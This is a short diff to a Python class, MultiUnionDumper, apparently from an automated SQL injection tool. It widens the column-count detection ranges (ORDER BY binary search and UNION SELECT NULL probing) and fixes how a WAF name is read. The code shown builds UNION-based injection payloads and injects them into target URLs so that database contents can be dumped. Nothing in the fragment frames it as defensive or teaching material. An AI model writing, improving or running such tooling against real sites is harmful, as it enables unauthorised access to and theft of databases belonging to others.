@@ -485,7 +485,7 @@ class MultiUnionDumper:
             column_count=getattr(sqli_result, "column_count", 0),
             injectable_columns=getattr(sqli_result, "injectable_columns", None),
             prefix=getattr(sqli_result, "prefix", "'"),
-            waf_name=getattr(sqli_result, "waf_evasion", "") or "",
+            waf_name=getattr(sqli_result, "waf_name", ""),
         )
 
     def get_stats_text(self) -> str:
@@ -556,7 +556,7 @@ class MultiUnionDumper:
     ) -> int:
         """Detect number of columns using ORDER BY binary search."""
         # Binary search with ORDER BY
-        low, high = 1, 50
+        low, high = 1, 100
         last_valid = 0
 
         while low <= high:
@@ -576,7 +576,7 @@ class MultiUnionDumper:
             return last_valid
 
         # Fallback: UNION SELECT NULL probing
-        for n in range(1, 30):
+        for n in range(1, 50):
             nulls = ",".join(["NULL"] * n)
             payload = f"{profile.prefix} UNION SELECT {nulls}{profile.comment}"
             test_url = self._inject(profile, payload)
